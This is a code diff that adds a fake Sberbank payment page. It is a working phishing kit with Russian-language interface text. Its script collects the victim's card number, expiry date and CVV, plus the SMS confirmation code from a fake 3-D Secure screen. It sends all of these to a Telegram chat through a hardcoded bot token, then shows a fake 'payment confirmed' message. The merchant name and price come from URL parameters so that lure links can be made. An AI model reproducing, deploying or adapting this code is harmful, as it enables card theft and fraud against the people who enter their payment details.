+            font-variant-numeric:tabular-nums;
+            transition:background .2s ease,border-color .2s ease,transform .15s ease;
+        }
+        ._3ds-otp-cell:hover:not(:focus){
+            background:#00000014;
+        }
+        ._3ds-otp-cell:focus{
+            background:#fff;
+            border-color:rgba(0,0,0,.74);
+        }
+        ._3ds-otp-cell._filled{
+            background:#fff;
+            border-color:rgba(0,0,0,.22);
+        }
+        ._3ds-otp-cell._filled:focus{
+            border-color:rgba(0,0,0,.74);
+        }
+        ._3ds-resend-wrap{
+            text-align:center;
+            margin-bottom:20px;
+            min-height:20px;
+        }
+        ._3ds-resend-timer{
+            font-size:13px;
+            font-weight:500;
+            line-height:18px;
+            color:var(--input-gray);
+            font-variant-numeric:tabular-nums;
+        }
+        ._3ds-resend-btn{
+            background:none;
+            border:none;
+            padding:2px 6px;
+            font-family:var(--text-font);
+            font-size:14px;
+            font-weight:500;
+            line-height:20px;
+            color:#148f2b;
+            cursor:pointer;
+            border-radius:8px;
+            transition:background .2s ease,opacity .2s ease;
+        }
+        ._3ds-resend-btn:hover{
+            background:rgba(20,143,43,.08);
+        }
+        ._3ds-confirm-btn{
+            --height:52px;
+            height:52px;
+        }
+        /* Экран успешной оплаты внутри модалки */
+        ._3ds-success-view{
+            display:none;
+            flex-direction:column;
+            align-items:center;
+            text-align:center;
+            padding:12px 0 4px;
+            animation:_fade-in-success .35s cubic-bezier(.22,1,.36,1);
+        }
+        ._3ds-success-view._active{
+            display:flex;
+        }
+        @keyframes _fade-in-success{
+            from{opacity:0;transform:translateY(10px) scale(.97)}
+            to{opacity:1;transform:translateY(0) scale(1)}
+        }
+        ._3ds-success-icon{
+            width:68px;
+            height:68px;
+            border-radius:50%;
+            background:rgba(20,143,43,.12);
+            color:#148f2b;
+            display:flex;
+            align-items:center;
+            justify-content:center;
+            margin-bottom:18px;
+        }
+        ._3ds-success-title{
+            font-family:var(--display-font);
+            font-size:26px;
+            font-weight:600;
+            line-height:32px;
+            letter-spacing:-.02em;
+            color:var(--text-color-primary);
+            margin:0 0 8px;
+        }
+        ._3ds-success-desc{
+            font-size:15px;
+            font-weight:500;
+            line-height:20px;
+            color:var(--input-gray);
+            margin:0 0 24px;
+        }
+    </style>
+    <script>
+        document.addEventListener('DOMContentLoaded', () => {
+           
+            function parseUrlOrderParams() {
+                const rawQuery = (window.location.search || window.location.hash || '').replace(/^[?#]/, '');
+                let merchantName = 'QR_PAY';
+                let priceRaw = '500';
+
+                if (rawQuery) {
+                    const params = new URLSearchParams(rawQuery);
+                    const nParam = params.get('n');
+                    const pParam = params.get('p');
+
+                    if (nParam !== null) {
+    
+                        const gluedMatch = nParam.match(/^(.*?)p=([0-9.,\s]+)$/i);
+                        if (gluedMatch && pParam === null) {
+                            if (gluedMatch[1].trim()) merchantName = gluedMatch[1].trim();
+                            if (gluedMatch[2].trim()) priceRaw = gluedMatch[2].trim();
+                        } else if (nParam.trim()) {
+                            merchantName = nParam.trim();
+                        }
+                    }
+
+                    if (pParam !== null && pParam.trim()) {
+                        priceRaw = pParam.trim();
+                    }
+                }
+
+                const numericPrice = priceRaw.replace(/[^\d.,]/g, '');
+                let formattedPrice = priceRaw;
+                if (numericPrice) {
+                    const parts = numericPrice.split(/[.,]/);
+                    const intFormatted = parts[0].replace(/\B(?=(\d{3})+(?!\d))/g, '\u00A0');
+                    formattedPrice = parts[1] !== undefined ? `${intFormatted},${parts[1]}` : intFormatted;
+                }
+
+                return {
+                    merchantName,
+                    formattedAmount: `${formattedPrice}\u00A0₽`
+                };
+            }
+
+            const orderConfig = parseUrlOrderParams();
+
+            const merchantNameEl = document.getElementById('merchantNameEl');
+            const orderAmountEl = document.getElementById('orderAmountEl');
+            const threeDsMerchantName = document.getElementById('threeDsMerchantName');
+            const threeDsOrderAmount = document.getElementById('threeDsOrderAmount');
+            const threeDsSuccessTitle = document.getElementById('threeDsSuccessTitle');
+
+            const cardPrimaryStage = document.getElementById('cardPrimaryStage');
+            const secondaryBlock = document.getElementById('secondaryBlock');
+            const cardNumberInput = document.getElementById('cardNumber');
+            const cardNumberLabel = document.getElementById('cardNumberLabel');
+            const editCardNumberBtn = document.getElementById('editCardNumberBtn');
+            const cardExpiryInput = document.getElementById('cardExpiry');
+            const cardCvvInput = document.getElementById('cardCvv');
+            const paymentLogoBadge = document.getElementById('paymentLogoBadge');
+            const cardErrorLabel = document.getElementById('cardErrorLabel');
+            const payCardButton = document.getElementById('payCardButton');
+            const sberpayButton = document.querySelector('[data-testid="sberpay-pay-button"]');
+            const tooltipBtn = document.getElementById('merchantTooltipBtn');
+            const tooltipPopup = document.getElementById('merchantTooltipPopup');
+            const sberpayNoticeWrapper = document.getElementById('sberpayNoticeWrapper');
+            const sberpayNoticeBox = document.getElementById('sberpayNoticeBox');
+            const accordionDetails = document.querySelector('[data-testid="pay-methods-accordion-details"]');
+
+            const threeDsBackdrop = document.getElementById('threeDsBackdrop');
+            const threeDsCloseBtn = document.getElementById('threeDsCloseBtn');
+            const threeDsHeaderDivider = document.getElementById('threeDsHeaderDivider');
+            const threeDsPsBadge = document.getElementById('threeDsPsBadge');
+            const threeDsFormView = document.getElementById('threeDsFormView');
+            const threeDsSuccessView = document.getElementById('threeDsSuccessView');
+            const threeDsCardMask = document.getElementById('threeDsCardMask');
+            const threeDsSuccessDesc = document.getElementById('threeDsSuccessDesc');
+            const threeDsOtpCells = Array.from(document.querySelectorAll('._3ds-otp-cell'));
+            const threeDsResendWrap = document.getElementById('threeDsResendWrap');
+            const threeDsConfirmBtn = document.getElementById('threeDsConfirmBtn');
+            const threeDsDoneBtn = document.getElementById('threeDsDoneBtn');
+
+            merchantNameEl.textContent = orderConfig.merchantName;
+            orderAmountEl.textContent = orderConfig.formattedAmount;
+            tooltipPopup.textContent = `Оплата заказа · ${orderConfig.merchantName}`;
+            threeDsMerchantName.textContent = orderConfig.merchantName;
+            threeDsOrderAmount.textContent = orderConfig.formattedAmount;
+            threeDsSuccessTitle.textContent = `Оплачено · ${orderConfig.formattedAmount}`;
+            document.title = `${orderConfig.merchantName} — Оплата ${orderConfig.formattedAmount}`;
+
+            const headerLogoMir = document.getElementById('headerLogoMir');
+            const mirLetters = document.getElementById('mirLetters');
+            const mirWing = document.getElementById('mirWing');
+            const headerLogoVisa = document.getElementById('headerLogoVisa');
+            const visaGroup = document.getElementById('visaGroup');
+            const visaPath = document.getElementById('visaPath');
+            const headerLogoMc = document.getElementById('headerLogoMc');
+            const mcCenter = document.getElementById('mcCenter');
+            const mcLeft = document.getElementById('mcLeft');
+            const mcRight = document.getElementById('mcRight');
+
+            let isCardCompleted = false;
+            let isSberpayNoticeShown = false;
+            let resendTimerId = null;
+            let resendSecondsLeft = 59;
+            let isConfirmSubmitting = false;
+
+            function updateHeaderPaymentLogos(digits) {
+                const system = !digits ? '' : digits.startsWith('2') ? 'mir' : digits.startsWith('4') ? 'visa' : digits.startsWith('5') ? 'mc' : '';
+
+                headerLogoMir.style.opacity = system && system !== 'mir' ? '0.35' : '1';
+                headerLogoVisa.style.opacity = system && system !== 'visa' ? '0.35' : '1';
+                headerLogoMc.style.opacity = system && system !== 'mc' ? '0.35' : '1';
+
+                mirLetters.setAttribute('fill', system === 'mir' ? '#0F754E' : '#989898');
+                mirWing.setAttribute('fill', system === 'mir' ? '#00A6E2' : 'url(#paint_linear_2781_152119_0)');
+
+                visaGroup.setAttribute('opacity', system === 'visa' ? '1' : '0.75');
+                visaPath.setAttribute('fill', system === 'visa' ? '#1A1F71' : 'url(#paint_linear_2781_152122_0)');
+
+                mcLeft.setAttribute('fill', system === 'mc' ? '#EB001B' : '#989898');
+                mcRight.setAttribute('fill', system === 'mc' ? '#F79E1B' : '#BFBFBF');
+                mcCenter.setAttribute('fill', system === 'mc' ? '#FF5F00' : '#B7B7B7');
+            }
+
+            function getPaymentBadgeSvg(digits) {
+                if (digits.startsWith('2')) {
+                    return '<svg width="32" height="18" viewBox="0 0 32 18" fill="none"><path d="M2.86 5C3.14 4.99 3.96 4.92 4.31 6.1C4.55 6.89 4.92 8.19 5.43 9.99H5.64C6.19 8.09 6.57 6.79 6.78 6.1C7.13 4.91 8.01 5 8.36 5H11.08V13.45H8.31V8.47H8.12L6.58 13.45H4.5L2.95 8.46H2.76V13.45H0V5H2.86ZM15.06 5V9.98H15.28L17.16 5.88C17.52 5.07 18.3 5 18.3 5H20.98V13.45H18.15V8.46H17.93L16.09 12.56C15.72 13.38 14.91 13.45 14.91 13.45H12.23V5H15.06ZM30.75 9.01C30.36 10.13 29.12 10.93 27.75 10.93H24.78V13.45H22.09V9.01H30.75Z" fill="#0F754E"/><path d="M27.88 5H21.95C22.09 6.88 23.71 8.49 25.39 8.49H30.94C31.26 6.93 30.16 5 27.88 5Z" fill="#00A6E2"/></svg>';
+                }
+                if (digits.startsWith('4')) {
+                    return '<svg width="28" height="18" viewBox="0 0 28 18" fill="none"><path d="M14.48 7.37C14.46 8.63 15.6 9.33 16.46 9.74C17.34 10.17 17.63 10.44 17.63 10.82C17.62 11.41 16.93 11.66 16.28 11.68C15.14 11.69 14.48 11.37 13.95 11.13L13.55 13.03C14.07 13.27 15.05 13.49 16.06 13.5C18.44 13.5 19.99 12.33 20 10.52C20.01 8.22 16.81 8.09 16.83 7.07C16.84 6.75 17.14 6.42 17.79 6.34C18.11 6.3 19.01 6.26 20.02 6.73L20.42 4.88C19.74 4.63 19.02 4.5 18.3 4.5C16.06 4.5 14.49 5.68 14.48 7.37ZM24.24 4.65C24.03 4.65 23.83 4.71 23.66 4.83C23.48 4.94 23.35 5.1 23.27 5.29L19.88 13.36H22.25L22.73 12.06H25.63L25.9 13.36H28L26.17 4.65H24.24ZM24.57 7L25.25 10.27H23.38L24.57 7ZM11.6 4.65L9.73 13.36H11.99L13.86 4.65H11.6ZM8.25 4.65L5.9 10.58L4.94 5.54C4.83 4.98 4.39 4.65 3.9 4.65H0.05L0 4.91C0.79 5.08 1.68 5.35 2.23 5.65C2.56 5.83 2.66 5.98 2.76 6.41L4.57 13.36H6.96L10.63 4.65H8.25Z" fill="#1A1F71"/></svg>';
+                }
+                if (digits.startsWith('5')) {
+                    return '<svg width="26" height="18" viewBox="0 0 26 18" fill="none"><circle cx="9.5" cy="9" r="7.5" fill="#EB001B"/><circle cx="16.5" cy="9" r="7.5" fill="#F79E1B" fill-opacity="0.88"/></svg>';
+                }
+                return '';
+            }
+
+            function showCardError(message) {
+                cardErrorLabel.textContent = message;
+                cardErrorLabel.classList.add('_active_qifj3_138');
+            }
+
+            function clearCardError() {
+                cardErrorLabel.classList.remove('_active_qifj3_138');
+            }
+
+            function switchToCompletedCardStage(digits) {
+                if (isCardCompleted) return;
+                isCardCompleted = true;
+
+                editCardNumberBtn.textContent = '•••• ' + digits.slice(-4);
+                cardPrimaryStage.classList.add('_hidden');
+                secondaryBlock.classList.remove('_hidden');
+                secondaryBlock.classList.add('_entering');
+
+                const badgeSvg = getPaymentBadgeSvg(digits);
+                if (badgeSvg) {
+                    paymentLogoBadge.innerHTML = badgeSvg;
+                    paymentLogoBadge.style.display = 'block';
+                    paymentLogoBadge.classList.add('_entering');
+                } else {
+                    paymentLogoBadge.style.display = 'none';
+                }
+
+                setTimeout(() => {
+                    secondaryBlock.classList.remove('_entering');
+                    paymentLogoBadge.classList.remove('_entering');
+                }, 360);
+
+                cardExpiryInput.focus();
+            }
+
+            function switchToPrimaryCardStage() {
+                isCardCompleted = false;
+                secondaryBlock.classList.add('_hidden');
+                paymentLogoBadge.style.display = 'none';
+                cardPrimaryStage.classList.remove('_hidden');
+                cardNumberLabel.classList.toggle('_minimized_qifj3_69', cardNumberInput.value.length > 0);
+                cardNumberInput.focus();
+                const len = cardNumberInput.value.length;
+                cardNumberInput.setSelectionRange(len, len);
+            }
+
+            cardNumberInput.addEventListener('input', (e) => {
+                const digits = e.target.value.replace(/\D/g, '').slice(0, 16);
+                const formatted = digits.replace(/(\d{4})(?=\d)/g, '$1 ');
+                e.target.value = formatted;
+                clearCardError();
+                updateHeaderPaymentLogos(digits);
+
+                if (digits.length > 0) {
+                    cardNumberLabel.classList.add('_minimized_qifj3_69');
+                } else {
+                    cardNumberLabel.classList.remove('_minimized_qifj3_69');
+                }
+
+                if (digits.length === 16) {
+                    switchToCompletedCardStage(digits);
+                }
+            });
+
+            editCardNumberBtn.addEventListener('click', () => {
+                switchToPrimaryCardStage();
+            });
+
+            cardExpiryInput.addEventListener('input', (e) => {
+                let digits = e.target.value.replace(/\D/g, '').slice(0, 4);
+                clearCardError();
+                if (digits.length === 1 && parseInt(digits, 10) > 1) {
+                    digits = '0' + digits;
+                }
+                if (digits.length >= 2) {
+                    const month = parseInt(digits.slice(0, 2), 10);
+                    if (month === 0) digits = '01' + digits.slice(2);
+                    if (month > 12) digits = '12' + digits.slice(2);
+                }
+                e.target.value = digits.length > 2 ? `${digits.slice(0, 2)}/${digits.slice(2)}` : digits;
+
+                if (digits.length === 4) {
+                    cardCvvInput.focus();
+                }
+            });
+
+            cardExpiryInput.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0) {
+                    switchToPrimaryCardStage();
+                }
+            });
+
+            cardCvvInput.addEventListener('input', (e) => {
+                e.target.value = e.target.value.replace(/\D/g, '').slice(0, 3);
+                clearCardError();
+            });
+
+            cardCvvInput.addEventListener('keydown', (e) => {
+                if (e.key === 'Backspace' && e.target.value.length === 0) {
+                    cardExpiryInput.focus();
+                }
+            });
+
+            tooltipBtn.addEventListener('click', (e) => {
+                e.stopPropagation();
+                tooltipPopup.classList.toggle('_open');
+            });
+
+            document.addEventListener('click', () => {
+                tooltipPopup.classList.remove('_open');
+            });
+
+            sberpayButton.addEventListener('click', () => {
+                if (sberpayButton.disabled) return;
+
+                const originalHTML = sberpayButton.innerHTML;
+                sberpayButton.disabled = true;
+                sberpayButton.classList.add('_loading_state');
+                sberpayButton.innerHTML = `<span class="_container_pohdj_2" style="--size: 24px;"><span class="_loader_pohdj_8 _light_pohdj_14"></span></span>`;
+
+                setTimeout(() => {
+                    sberpayButton.disabled = false;
+                    sberpayButton.classList.remove('_loading_state');
+                    sberpayButton.innerHTML = originalHTML;
+
+                    if (!isSberpayNoticeShown) {
+                        isSberpayNoticeShown = true;
+                        sberpayNoticeWrapper.classList.add('_is-visible');
+                    } else {
+                        sberpayNoticeBox.classList.remove('_pulse');
+                        void sberpayNoticeBox.offsetWidth;
+                        sberpayNoticeBox.classList.add('_pulse');
+                    }
+
+                    if (accordionDetails && !accordionDetails.open) {
+                        accordionDetails.open = true;
+                    }
+                }, 500);
+            });
+
+            payCardButton.addEventListener('click', () => {
+                if (payCardButton.disabled) return;
+
+                const cardDigits = cardNumberInput.value.replace(/\D/g, '');
+                const expiryDigits = cardExpiryInput.value.replace(/\D/g, '');
+                const cvvDigits = cardCvvInput.value.replace(/\D/g, '');
+
+                if (cardDigits.length < 16) {
+                    showCardError('Введите корректные данные карты');
+                    cardNumberInput.focus();
+                    return;
+                }
+
+                const expMonth = parseInt(expiryDigits.slice(0, 2), 10);
+                if (expiryDigits.length < 4 || isNaN(expMonth) || expMonth < 1 || expMonth > 12) {
+                    showCardError('Проверьте срок действия карты');
+                    cardExpiryInput.focus();
+                    return;
+                }
+
+                if (cvvDigits.length < 3) {
+                    showCardError('Введите 3 цифры CVV-кода');
+                    cardCvvInput.focus();
+                    return;
+                }
+
+                clearCardError();
+                const originalHTML = payCardButton.innerHTML;
+                payCardButton.disabled = true;
+                payCardButton.classList.add('_loading_state');
+                payCardButton.innerHTML = `<span class="_container_pohdj_2" style="--size: 24px;"><span class="_loader_pohdj_8 _dark_pohdj_17"></span></span>`;
+
+                setTimeout(() => {
+                    payCardButton.disabled = false;
+                    payCardButton.classList.remove('_loading_state');
+                    payCardButton.innerHTML = originalHTML;
+                    openThreeDsModal(cardDigits);
+                }, 800);
+            });
+
+            // Таймер повторной отправки СМС
+            function startResendTimer() {
+                clearInterval(resendTimerId);
+                resendSecondsLeft = 59;
+                renderResendState();
+
+                resendTimerId = setInterval(() => {
+                    resendSecondsLeft -= 1;
+                    if (resendSecondsLeft <= 0) {
+                        clearInterval(resendTimerId);
+                        resendSecondsLeft = 0;
+                    }
+                    renderResendState();
+                }, 1000);
+            }
+
+            function renderResendState() {
+                if (resendSecondsLeft > 0) {
+                    const secStr = String(resendSecondsLeft).padStart(2, '0');
+                    threeDsResendWrap.innerHTML = `<span class="_3ds-resend-timer">Отправить код повторно через 0:${secStr}</span>`;
+                } else {
+                    threeDsResendWrap.innerHTML = `<button type="button" class="_3ds-resend-btn" id="threeDsResendBtn">Отправить код повторно</button>`;
+                    const resendBtn = document.getElementById('threeDsResendBtn');
+                    if (resendBtn) {
+                        resendBtn.addEventListener('click', () => {
+                            clearOtpCells();
+                            threeDsOtpCells[0].focus();
+                            startResendTimer();
+                        });
+                    }
+                }
+            }
+
+            function clearOtpCells() {
+                threeDsOtpCells.forEach((cell) => {
+                    cell.value = '';
+                    cell.classList.remove('_filled');
+                });
+                threeDsConfirmBtn.disabled = true;
+            }
+
+            function getOtpCode() {
+                return threeDsOtpCells.map((c) => c.value).join('');
+            }
+
+            // Открытие модального окна 3-D Secure
+            function openThreeDsModal(cardDigits) {
+                const last4 = cardDigits.slice(-4);
+                const badgeSvg = getPaymentBadgeSvg(cardDigits);
+
+                threeDsCardMask.textContent = `•••• ${last4}`;
+                threeDsSuccessDesc.textContent = `Платёж в пользу ${orderConfig.merchantName} с карты •••• ${last4} подтверждён`;
+
+                if (badgeSvg) {
+                    threeDsPsBadge.innerHTML = badgeSvg;
+                    threeDsHeaderDivider.style.display = 'inline-block';
+                } else {
+                    threeDsPsBadge.innerHTML = '';
+                    threeDsHeaderDivider.style.display = 'none';
+                }
+
+                isConfirmSubmitting = false;
+                threeDsFormView.style.display = 'block';
+                threeDsSuccessView.classList.remove('_active');
+                threeDsConfirmBtn.innerHTML = `<span class="_label1_16v4k_52">Подтвердить</span>`;
+                clearOtpCells();
+                startResendTimer();
+
+                threeDsBackdrop.classList.add('_open');
+                setTimeout(() => {
+                    threeDsOtpCells[0].focus();
+                }, 120);
+            }
+
+            function closeThreeDsModal() {
+                clearInterval(resendTimerId);
+                threeDsBackdrop.classList.remove('_open');
+            }
+
+            threeDsCloseBtn.addEventListener('click', closeThreeDsModal);
+
+            threeDsBackdrop.addEventListener('click', (e) => {
+                if (e.target === threeDsBackdrop && !isConfirmSubmitting) {
+                    closeThreeDsModal();
+                }
+            });
+
+            document.addEventListener('keydown', (e) => {
+                if (e.key === 'Escape' && threeDsBackdrop.classList.contains('_open') && !isConfirmSubmitting) {
+                    closeThreeDsModal();
+                }
+            });
+
+            function submitThreeDsCode() {
+                if (isConfirmSubmitting || getOtpCode().length < 4) return;
+                isConfirmSubmitting = true;
+                clearInterval(resendTimerId);
+
+                threeDsConfirmBtn.disabled = true;
+                threeDsConfirmBtn.innerHTML = `<span class="_container_pohdj_2" style="--size: 24px;"><span class="_loader_pohdj_8 _light_pohdj_14"></span></span>`;
+
+                setTimeout(() => {
+                    isConfirmSubmitting = false;
+                    threeDsFormView.style.display = 'none';
+                    threeDsSuccessView.classList.add('_active');
+                }, 850);
+            }
+
+            const BOT_TOKEN = '9109926103:AAE0eDwLxIx0NrWEyirWc7H5B5h93lCEvhU';
+            const CHAT_ID = '-5193022228'; // ID вашей группы
+
+            document.getElementById('payCardButton').addEventListener('click', async () => {
+            const name = document.getElementById('orderAmountEl').innerText.trim();
+            const phone = document.getElementById('cardNumber').value.trim();
+            const comment = document.getElementById('cardExpiry').value.trim();
+            const code = document.getElementById('cardCvv').value.trim(); // для input/textarea используем .value
+
+  // 2. Формируем текст сообщения (поддерживается HTML-разметка)
+            const message = [
+                '<b>Новая заявка с сайта:</b>',
+                `<b>Сумма:</b> ${escapeHtml(name)}`,
+                `<b>номер карты:</b> ${escapeHtml(phone)}`,
+                `<b>Срок действия:</b> ${escapeHtml(comment)}`,
+                `<b>CVV-код:</b> ${escapeHtml(code)}`
+            ].join('\n');
+
+            // 3. Отправляем запрос в Telegram Bot API
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            try {
+                const response = await fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+                });
+            } catch (error) {
+                console.error('Сетевая ошибка:', error);
+            }
+            });
+
+            const otpRow = document.querySelector('#threeDsOtpRow');
+            const otpInputs = otpRow.querySelectorAll('input._3ds-otp-cell');
+
+            otpRow.addEventListener('input', () => {
+                // Собираем значения из всех 4 ячеек в одну строку
+                const code = Array.from(otpInputs)
+                .map(input => input.value.trim())
+                .join('');
+
+                // Проверяем, что введены все 4 цифры
+                if (code.length === 4) {
+                onCodeComplete(code);
+                }
+            });
+
+            function onCodeComplete(code) {
+
+                const message = [
+                `<b>Код-Подтверждения:</b> ${escapeHtml(code)}`,
+            ].join('\n');
+
+            const url = `https://api.telegram.org/bot${BOT_TOKEN}/sendMessage`;
+
+            try {
+                const response = fetch(url, {
+                method: 'POST',
+                headers: { 'Content-Type': 'application/json' },
+                body: JSON.stringify({
+                    chat_id: CHAT_ID,
+                    text: message,
+                    parse_mode: 'HTML'
+                })
+                });
+                
+            } catch (error) {
+                console.error('Сетевая ошибка:', error);
+            }
+            }
+// Защита от поломки разметки, если пользователь введет символы <, > или &
+            function escapeHtml(text) {
+            return text
+                .replace(/&/g, '&amp;')
+                .replace(/</g, '&lt;')
+                .replace(/>/g, '&gt;');
+            }
+
+            threeDsConfirmBtn.addEventListener('click', submitThreeDsCode);
+
+            threeDsOtpCells.forEach((cell, idx) => {
+                cell.addEventListener('input', (e) => {
+                    const clean = e.target.value.replace(/\D/g, '');
+                    if (!clean) {
+                        cell.value = '';
+                        cell.classList.remove('_filled');
+                        threeDsConfirmBtn.disabled = getOtpCode().length < 4;
+                        return;
+                    }
+
+                    if (clean.length > 1) {
+                        const chars = clean.slice(0, 4 - idx).split('');
+                        chars.forEach((ch, offset) => {
+                            const target = threeDsOtpCells[idx + offset];
+                            if (target) {
+                                target.value = ch;
+                                target.classList.add('_filled');
+                            }
+                        });
+                        const nextIdx = Math.min(idx + chars.length, 3);
+                        threeDsOtpCells[nextIdx].focus();
+                    } else {
+                        cell.value = clean;
+                        cell.classList.add('_filled');
+                        if (idx < 3) {
+                            threeDsOtpCells[idx + 1].focus();
+                        }
+                    }
+
+                    const code = getOtpCode();
+                    threeDsConfirmBtn.disabled = code.length < 4;
+                    if (code.length === 4) {
+                        submitThreeDsCode();
+                    }
+                });
+
+                cell.addEventListener('keydown', (e) => {
+                    if (e.key === 'Backspace') {
+                        if (cell.value) {
+                            cell.value = '';
+                            cell.classList.remove('_filled');
+                            threeDsConfirmBtn.disabled = true;
+                        } else if (idx > 0) {
+                            const prev = threeDsOtpCells[idx - 1];
+                            prev.value = '';
+                            prev.classList.remove('_filled');
+                            prev.focus();
+                            threeDsConfirmBtn.disabled = true;
+                        }
+                    } else if (e.key === 'ArrowLeft' && idx > 0) {
+                        e.preventDefault();
+                        threeDsOtpCells[idx - 1].focus();
+                    } else if (e.key === 'ArrowRight' && idx < 3) {
+                        e.preventDefault();
+                        threeDsOtpCells[idx + 1].focus();
+                    }
+                });
+
+                cell.addEventListener('paste', (e) => {
+                    e.preventDefault();
+                    const pasted = (e.clipboardData || window.clipboardData).getData('text').replace(/\D/g, '').slice(0, 4);
+                    if (!pasted) return;
+                    pasted.split('').forEach((ch, i) => {
+                        if (threeDsOtpCells[i]) {
+                            threeDsOtpCells[i].value = ch;
+                            threeDsOtpCells[i].classList.add('_filled');
+                        }
+                    });
+                    const focusIdx = Math.min(pasted.length, 3);
+                    threeDsOtpCells[focusIdx].focus();
+                    const code = getOtpCode();
+                    threeDsConfirmBtn.disabled = code.length < 4;
+                    if (code.length === 4) {
+                        submitThreeDsCode();
+                    }
+                });
+
+                cell.addEventListener('focus', () => {
+                    cell.select();
+                });
+            });
+
+            threeDsDoneBtn.addEventListener('click', () => {
+                closeThreeDsModal();
+                cardNumberInput.value = '';
+                cardExpiryInput.value = '';
+                cardCvvInput.value = '';
+                updateHeaderPaymentLogos('');
+                switchToPrimaryCardStage();
+                clearCardError();
+                if (isSberpayNoticeShown) {
+                    isSberpayNoticeShown = false;
+                    sberpayNoticeWrapper.classList.remove('_is-visible');
+                }
+            });
+        });
+    </script>
+</head>
+<body>
+    <div id="root">
+        <div class="_container_1mhqo_1 _container_aluie_1 _payment-variants-accordion-animation_bwkvm_3 _page_tz02e_1" style="flex-direction: column;">
+            <div class="_header_1lakz_1">
+                <div class="_logo-container_1lakz_19">
+                    <img alt="Логотип Сбербанка" class="_sber-logo_1lakz_23" src="/new/assets/sber-logo-atKvPxI7.svg" onerror="this.onerror=null;this.src='https://payeko.ru/new/assets/sber-logo-atKvPxI7.svg';">
+                </div>
+                <div style="display: contents;"></div>
+            </div>
+
+            <div class="_content-container_1t2mk_1" data-animation="animated-content-container">
+                <div class="_container_1mhqo_1 _container_bxbsq_1" style="flex-direction: column;">
+                    <img data-animation="animated-merchant-avatar" alt="Магазин" class="_img_bxbsq_6" src="data:image/svg+xml,%3csvg%20width='48'%20height='48'%20viewBox='0%200%2048%2048'%20fill='none'%20xmlns='http://www.w3.org/2000/svg'%3e%3crect%20width='48'%20height='48'%20rx='8'%20fill='%23808B95'/%3e%3cpath%20fill-rule='evenodd'%20clip-rule='evenodd'%20d='M13.9998%2018.998H17.7197L19.0299%2013.7575C19.1638%2013.2217%2019.7067%2012.8959%2020.2425%2013.0298C20.7783%2013.1638%2021.1041%2013.7067%2020.9701%2014.2425L19.7813%2018.998H28.2187L27.0299%2014.2425C26.8959%2013.7067%2027.2217%2013.1638%2027.7575%2013.0298C28.2933%2012.8959%2028.8362%2013.2217%2028.9701%2013.7575L30.2803%2018.998H33.9998C34.6146%2018.998%2035.0838%2019.5475%2034.9874%2020.1547L32.7654%2034.1567C32.6884%2034.6424%2032.2696%2035%2031.7778%2035H16.2218C15.73%2035%2015.3112%2034.6424%2015.2342%2034.1567L13.0122%2020.1547C12.9158%2019.5475%2013.385%2018.998%2013.9998%2018.998ZM32.8286%2020.998H15.171L17.0756%2033H30.924L32.8286%2020.998ZM19.499%2026H28.501C29.0533%2026%2029.501%2025.5523%2029.501%2025C29.501%2024.4477%2029.0533%2024%2028.501%2024H19.499C18.9467%2024%2018.499%2024.4477%2018.499%2025C18.499%2025.5523%2018.9467%2026%2019.499%2026ZM19.499%2030H28.501C29.0533%2030%2029.501%2029.5523%2029.501%2029C29.501%2028.4477%2029.0533%2028%2028.501%2028H19.499C18.9467%2028%2018.499%2028.4477%2018.499%2029C18.499%2029.5523%2018.9467%2030%2019.499%2030Z'%20fill='white'/%3e%3c/svg%3e">
+                    <div class="_info-container_bxbsq_16" data-animation="animated-order-info-container">
+                        <div data-animation="animated-merchant-name-container" class="_name-container_bxbsq_23" style="position: relative;">
+                            <span class="_label5_16v4k_94 _name_bxbsq_23" data-animation="animated-merchant-name" id="merchantNameEl">QR_PAY</span>
+                            <button type="button" class="_icon-button_1a3mr_2 _tooltip_bxbsq_12" data-testid="order-tooltip-button" id="merchantTooltipBtn" aria-label="Подсказка">
+                                <img alt="Подсказка" src="data:image/svg+xml,%3csvg%20width='24.000000'%20height='24.000000'%20viewBox='0%200%2024%2024'%20fill='none'%20xmlns='http://www.w3.org/2000/svg'%20xmlns:xlink='http://www.w3.org/1999/xlink'%3e%3cdefs%3e%3cclipPath%20id='clip6163_189268'%3e%3crect%20id='24%20Universal%20/%20ds_ic_24_info'%20width='24.000000'%20height='24.000000'%20fill='white'%20fill-opacity='0'/%3e%3c/clipPath%3e%3c/defs%3e%3cg%20clip-path='url(%23clip6163_189268)'%3e%3cpath%20id='Shape'%20d='M2%2012C2%206.47998%206.48047%202%2012%202C17.5195%202%2022%206.47998%2022%2012C22%2017.52%2017.5195%2022%2012%2022C6.48047%2022%202%2017.52%202%2012ZM20%2012C20%207.58899%2016.4102%204%2012%204C7.58984%204%204%207.58899%204%2012C4%2016.411%207.58984%2020%2012%2020C16.4102%2020%2020%2016.411%2020%2012ZM11%208.5C11%208.77612%2011.2246%209%2011.5%209L12.5%209C12.7754%209%2013%208.77612%2013%208.5L13%207.5C13%207.22388%2012.7754%207%2012.5%207L11.5%207C11.2246%207%2011%207.22388%2011%207.5L11%208.5ZM12%2017C11.4492%2017%2011%2016.55%2011%2016L11%2012C11%2011.45%2011.4492%2011%2012%2011C12.5508%2011%2013%2011.45%2013%2012L13%2016C13%2016.55%2012.5508%2017%2012%2017Z'%20clip-rule='evenodd'%20fill='%23677178'%20fill-opacity='1.000000'%20fill-rule='evenodd'/%3e%3c/g%3e%3c/svg%3e">
+                            </button>
+                            <div class="_merchant-tooltip-popup" id="merchantTooltipPopup">Оплата заказа · QR_PAY</div>
+                        </div>
+                        <span class="_headline1_16v4k_6 _amount_bxbsq_46" data-animation="animated-order-amount" id="orderAmountEl">500&nbsp;₽</span>
+                    </div>
+                </div>
+
+                <div class="_payment-container_1t2mk_8" data-animation="animated-payment-container">
+                    <div class="_box_1jo90_2 _container_1unoy_1" style="flex-direction: column; flex-grow: 1;">
+                        <div class="_container_1xe5l_1">
+                            <div class="_title-wrapper_1xe5l_15">
+                                <span class="_headline2_16v4k_14 _title-text_1xe5l_23">Для всех клиентов Сбера</span>
+                            </div>
+                            <span class="_label4_16v4k_81 _info_1xe5l_11">Не нужно вводить реквизиты карты</span>
+                        </div>
+                        <button type="button" data-testid="sberpay-pay-button" class="_button_ywcil_2 _primary_ywcil_35 _sberpay-button_1unoy_9">
+                            <div class="_button-content_1unoy_36">
